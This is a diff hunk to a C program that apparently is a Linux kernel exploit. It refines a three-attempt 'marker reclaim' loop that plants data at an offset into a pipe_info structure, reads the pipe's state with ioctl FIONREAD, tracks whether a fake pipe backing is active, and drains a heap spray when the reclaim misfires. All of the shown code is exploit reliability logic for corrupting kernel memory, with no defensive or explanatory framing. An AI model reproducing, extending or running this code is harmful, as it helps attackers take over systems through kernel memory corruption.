@@ -3909,11 +3909,29 @@ int main(int argc, char **argv)
                     memset(&vr, 0, sizeof(vr));
                     for (int attempt = 1; attempt <= 3 && !vr.ok; attempt++)
                     {
+                        int avail = -1;
+
                         g_pipe_backing_active = 1;
                         logf("[+] marker reclaim attempt %d/3\n", attempt);
                         run_plant(g_pipe_addr + PIPE_INFO_BUF_OFF, 1, 6,
                                   &vr, raw, 0);
-                        if (!vr.ok && vr.retry)
+                        if (vr.ok)
+                        {
+                            if (ioctl(pf[0], FIONREAD, &avail) != 0)
+                                park_forever("marker pipe state unreadable");
+                            logf("[+] marker pipe available=%d\n", avail);
+                            if (avail == 0x1000)
+                                break;
+                            if (avail != 1)
+                                park_forever("marker pipe state unexpected");
+                            /* A reclaimed page was seen, but pipe->bufs
+                             * still points at its original single-byte
+                             * buffer. No fake backing is active. */
+                            g_pipe_backing_active = 0;
+                            drain_spray(0);
+                            memset(&vr, 0, sizeof(vr));
+                        }
+                        else if (vr.retry)
                         {
                             /* A retryable plant was never reaped, so it
                              * never installed a fake pipe backing. */
